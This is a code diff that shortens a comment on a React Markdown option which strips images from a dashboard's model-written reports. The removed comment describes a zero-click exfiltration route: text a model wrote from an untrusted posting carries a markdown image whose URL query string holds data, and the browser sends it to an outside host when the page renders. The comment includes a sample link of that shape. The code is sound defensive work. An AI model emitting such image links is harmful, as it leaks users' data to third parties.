@@ -1,14 +1,4 @@
-// Options every <ReactMarkdown> in the dashboard spreads in, so a markdown image
-// is never turned into an <img>.
-//
-// A report and what stands in it are text a model wrote from an untrusted
-// posting. `![x](https://host/p.png?cv=...)` in that text
-// makes the browser request the URL as soon as the page renders, with whatever
-// the model put in the query string, and nobody has to click anything. The
-// dashboard has no reason to show a remote image inside prose, so the element is
-// dropped instead of filtered by host. Links are left alone: they only go out on
-// a click.
-//
-// tests/lib/markdown-images.test.mjs fails if a <ReactMarkdown> in src/ does not
-// spread this, so a renderer added later cannot quietly bring the images back.
+// Every <ReactMarkdown> spreads this in, and tests/lib/markdown-images.test.mjs checks that.
+// A model wrote the text from an untrusted posting: an image address in it is requested as soon as the page shows, with whatever
+// the model put in the query. Links stay, because they go out only on a click.
 export const noMarkdownImages = { disallowedElements: ["img"] };
